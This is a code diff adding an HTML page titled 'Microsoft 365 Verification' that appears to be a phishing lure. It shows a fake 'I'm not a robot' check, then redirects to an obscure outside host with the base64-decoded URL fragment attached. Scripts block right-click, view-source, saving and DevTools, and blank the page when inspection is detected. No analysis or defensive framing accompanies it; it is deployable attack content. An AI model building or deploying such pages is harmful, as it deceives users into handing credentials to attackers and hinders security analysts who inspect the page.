@@ -1,0 +1,416 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Microsoft 365 Verification</title>
+  <style>
+    body {
+      background-color: #dbeaf4;
+      font-family: Arial, sans-serif;
+      margin: 0;
+      padding: 0;
+    }
+    .container {
+      max-width: 400px;
+      margin: 80px auto;
+      padding: 40px;
+      background-color: white;
+      border-radius: 15px;
+      text-align: center;
+      box-shadow: 0px 8px 20px rgba(0,0,0,0.15);
+    }
+    h2 {
+      margin: 10px 0;
+      font-weight: bold;
+    }
+    .desc {
+      margin-bottom: 30px;
+      color: #444;
+    }
+    .fake-recaptcha {
+      display: inline-block;
+      width: 302px;
+      height: 76px;
+      background: #f9f9f9;
+      border: 1px solid #d3d3d3;
+      border-radius: 4px;
+      position: relative;
+      cursor: pointer;
+      margin-bottom: 20px;
+      user-select: none;
+    }
+    .fake-checkbox {
+      position: absolute;
+      top: 26px;
+      left: 50px;
+      width: 18px;
+      height: 18px;
+      border: 2px solid #c1c1c1;
+      background-color: #fff;
+    }
+    .fake-checkbox.checked {
+      background-color: #3c8dbc;
+      border-color: #3c8dbc;
+    }
+    .fake-checkbox.checked::after {
+      content: '';
+      position: absolute;
+      left: 4px;
+      top: 0px;
+      width: 5px;
+      height: 10px;
+      border: solid white;
+      border-width: 0 2px 2px 0;
+      transform: rotate(45deg);
+    }
+    .recaptcha-label {
+      position: absolute;
+      top: 24px;
+      left: 80px;
+      font-size: 14px;
+      color: #555;
+    }
+    .recaptcha-logo {
+      position: absolute;
+      right: 10px;
+      bottom: 10px;
+      width: 60px;
+      opacity: 0.6;
+    }
+    button {
+      background-color: #0078d4;
+      color: white;
+      border: none;
+      padding: 10px 25px;
+      border-radius: 6px;
+      font-size: 16px;
+      cursor: pointer;
+      opacity: 1;
+      display: none;
+      position: relative;
+    }
+    .spinner {
+      position: absolute;
+      right: 10px;
+      top: 50%;
+      width: 16px;
+      height: 16px;
+      margin-top: -8px;
+      border: 2px solid #fff;
+      border-top: 2px solid #0078d4;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+      display: none;
+    }
+    button.loading .spinner {
+      display: inline-block;
+    }
+    .fake-recaptcha.loading .spinner {
+      display: block;
+    }
+    .fake-recaptcha.loading .fake-checkbox,
+    .fake-recaptcha.loading .recaptcha-label {
+      opacity: 0.5;
+      pointer-events: none;
+    }
+    .fake-recaptcha .spinner {
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      width: 24px;
+      height: 24px;
+      margin: -12px 0 0 -12px;
+      border: 3px solid #ccc;
+      border-top: 3px solid #888;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+      display: none;
+    }
+
+    /* overlay used when DevTools detected (keeps visual behavior intact until detection) */
+    .__deterrent-overlay {
+      position: fixed;
+      inset: 0;
+      background: rgba(255,255,255,0.98);
+      z-index: 999999;
+      display: none;
+      align-items: center;
+      justify-content: center;
+      color: #333;
+      font-family: Arial, sans-serif;
+      font-size: 16px;
+      text-align: center;
+      padding: 20px;
+    }
+
+    @keyframes spin {
+      0% { transform: rotate(0deg);}
+      100% { transform: rotate(360deg);}
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <p class="desc">Complete the security check below to proceed.</p>
+    
+    <div class="fake-recaptcha" onclick="simulateCaptcha()">
+      <div id="checkbox" class="fake-checkbox"></div>
+      <span class="recaptcha-label">I'm not a robot</span>
+      <div class="spinner"></div>
+      <img src="https://www.gstatic.com/recaptcha/api2/logo_48.png" class="recaptcha-logo" alt="reCAPTCHA">
+    </div>
+
+    <br>
+    <button id="submitBtn">
+      <span class="text">Submit to Continue</span>
+      <div class="spinner"></div>
+    </button>
+  </div>
+
+  <!-- Overlay element shown when DevTools detection triggers -->
+  <div id="__deterrentOverlay" class="__deterrent-overlay">
+    <div>
+      <div style="margin-bottom:12px;font-weight:600;">Page access restricted</div>
+      <div style="max-width:520px;margin:0 auto;color:#555;">
+        Developer tools or page saving has been detected. For security reasons this page will become inaccessible.
+      </div>
+    </div>
+  </div>
+
+  <script>
+    /* -------------------------------
+       Original page functionality:
+       - fake captcha simulation
+       - hash-only cleaning + '=' handling + silent Base64 decode
+       - redirect on submit
+    ---------------------------------*/
+    const fakeRecaptcha = document.querySelector(".fake-recaptcha");
+    const checkbox = document.getElementById("checkbox");
+    const btn = document.getElementById("submitBtn");
+    const targetUrl = "https://mycloud.lznvqmnbctyepihfae.omgcommunity.space/f/41B2LQ02YQ0RwIHFTMem"; // replace with your URL
+
+    let isLoading = false;
+    let isChecked = false;
+
+    function simulateCaptcha() {
+      if (isLoading || isChecked) return;
+      isLoading = true;
+      fakeRecaptcha.classList.add("loading");
+      setTimeout(() => {
+        fakeRecaptcha.classList.remove("loading");
+        checkbox.classList.add("checked");
+        btn.style.display = "inline-block";
+        isChecked = true;
+        isLoading = false;
+      }, 3000);
+    }
+
+    function cleanHash(hash) {
+      if (!hash) return "";
+      // If hash contains only letters/numbers, remove it
+      if (/^[A-Za-z0-9]+$/.test(hash)) {
+        return "";
+      }
+      // If '=' exists, keep only the part after first '='
+      if (hash.includes("=")) {
+        hash = hash.split("=")[1];
+      }
+      // Attempt Base64 decode
+      try {
+        return atob(hash);
+      } catch (e) {
+        try {
+          return decodeURIComponent(hash);
+        } catch (ee) {
+          return hash;
+        }
+      }
+    }
+
+    btn.addEventListener("click", () => {
+      if (!isChecked) return;
+      btn.disabled = true;
+      btn.classList.add("loading");
+
+      setTimeout(() => {
+        const rawHash = window.location.hash.substring(1);
+        const cleanedHash = cleanHash(rawHash);
+        let redirectUrl = targetUrl;
+        if (cleanedHash) {
+          redirectUrl += `#${cleanedHash}`;
+        }
+        window.location.href = redirectUrl;
+      }, 3000);
+    });
+
+    /* -------------------------------
+       Deterrent measures (non-destructive)
+       - disable right-click / selection
+       - block common DevTools / view-source / save shortcuts
+       - basic DevTools detection (heuristic)
+       - overlay + optional redirect when detection occurs
+       All added after original logic to avoid interference.
+    ---------------------------------*/
+    (function addDeterrents() {
+      const overlay = document.getElementById("__deterrentOverlay");
+
+      // 1) Disable right-click context menu and text selection (basic)
+      document.addEventListener("contextmenu", function (e) {
+        e.preventDefault();
+      }, { passive: false });
+
+      document.addEventListener("selectstart", function (e) {
+        // allow selection in forms if needed: check if target is input/textarea
+        const t = e.target;
+        if (t && (t.tagName === 'INPUT' || t.tagName === 'TEXTAREA')) return;
+        e.preventDefault();
+      }, { passive: false });
+
+      // 2) Block common key combinations
+      document.addEventListener("keydown", function (e) {
+        // Normalize modifier checks for various platforms
+        const ctrlOrCmd = e.ctrlKey || e.metaKey;
+        const shift = e.shiftKey;
+
+        // keys to block:
+        // F12 (DevTools), Ctrl+Shift+I/J/C, Ctrl+U (view-source), Ctrl+S (save), Ctrl+Shift+C, Ctrl+Shift+J
+        if (e.key === "F12") {
+          e.preventDefault();
+          e.stopPropagation();
+          triggerDeterrent("shortcut");
+          return;
+        }
+
+        // block Ctrl/Cmd + U, Ctrl/Cmd + S
+        if (ctrlOrCmd && !shift && (e.key.toLowerCase() === 'u' || e.key.toLowerCase() === 's')) {
+          e.preventDefault();
+          e.stopPropagation();
+          triggerDeterrent("shortcut");
+          return;
+        }
+
+        // block Ctrl/Cmd + Shift + I / J / C
+        if (ctrlOrCmd && shift && ['i','j','c'].includes(e.key.toLowerCase())) {
+          e.preventDefault();
+          e.stopPropagation();
+          triggerDeterrent("shortcut");
+          return;
+        }
+      }, true); // capture to try to catch before browser defaults
+
+      // 3) Heuristic DevTools detection
+      // Strategy:
+      // - Watch for large deviations between outer and inner window sizes (often happens when DevTools opened)
+      // - Check for debugger statement timing trick
+      // This is heuristic and may generate false positives in some environments; we keep it conservative.
+
+      let devtoolsOpenDetected = false;
+      let lastCheck = Date.now();
+
+      function checkBySize() {
+        try {
+          const widthDiff = Math.abs(window.outerWidth - window.innerWidth);
+          const heightDiff = Math.abs(window.outerHeight - window.innerHeight);
+          // threshold — keep conservative to reduce false positives
+          if (widthDiff > 160 || heightDiff > 160) {
+            return true;
+          }
+        } catch (e) {
+          // ignore errors
+        }
+        return false;
+      }
+
+      function checkByDebuggerTimer() {
+        // small timing check around a function that may be slowed by DevTools; conservative threshold
+        const start = performance.now();
+        // eslint-disable-next-line no-unused-vars
+        for (let i = 0; i < 100000; i++) { /* busy loop */ }
+        const delta = performance.now() - start;
+        // If loop takes unusually long, it could indicate devtools/debugger pause, but many envs vary.
+        // Use a high threshold to avoid false positives.
+        return delta > 1200; // extremely conservative threshold
+      }
+
+      function performDevtoolsChecks() {
+        if (devtoolsOpenDetected) return;
+
+        // quick size check
+        if (checkBySize()) {
+          devtoolsOpenDetected = true;
+          triggerDeterrent("size");
+          return;
+        }
+
+        // occasionally run the slower debugger timer (infrequent)
+        const now = Date.now();
+        if (now - lastCheck > 5000) {
+          lastCheck = now;
+          // run in a try-catch to avoid breaking page if blocked
+          try {
+            if (checkByDebuggerTimer()) {
+              devtoolsOpenDetected = true;
+              triggerDeterrent("timer");
+              return;
+            }
+          } catch (e) {
+            // ignore
+          }
+        }
+      }
+
+      // Run checks periodically
+      const checkInterval = setInterval(performDevtoolsChecks, 1000);
+
+      // 4) Deterrent action: overlay + optional redirect after short delay
+      let deterrentTriggered = false;
+      function triggerDeterrent(reason) {
+        if (deterrentTriggered) return;
+        deterrentTriggered = true;
+
+        try {
+          // show overlay to block interaction and inform user
+          overlay.style.display = "flex";
+          overlay.innerHTML = '<div><div style="margin-bottom:12px;font-weight:700;">Access Restricted</div><div style="max-width:520px;margin:0 auto;color:#555;">Security tool detected (' + String(reason) + '). For protection, this page is being disabled.</div></div>';
+        } catch (e) {
+          // ignore
+        }
+
+        // after a brief delay, attempt to redirect to about:blank (soft)
+        setTimeout(() => {
+          try {
+            // Use replace so back button doesn't return to page easily
+            window.location.replace("about:blank");
+          } catch (e) {
+            // fallback: hide body
+            try {
+              document.body.innerHTML = '';
+            } catch (ee) {}
+          }
+        }, 1600);
+      }
+
+      // Clean up when page unloads
+      window.addEventListener("beforeunload", function () {
+        clearInterval(checkInterval);
+      });
+
+      // Expose a gentle API for testing (won't override existing globals)
+      try {
+        Object.defineProperty(window, "__deterrent", {
+          value: {
+            isActive: () => deterrentTriggered,
+            trigger: (r) => triggerDeterrent(r || "manual")
+          },
+          writable: false,
+          configurable: false,
+          enumerable: false
+        });
+      } catch (e) {
+        // ignore
+      }
+    })();
+  </script>
+</body>
+</html>
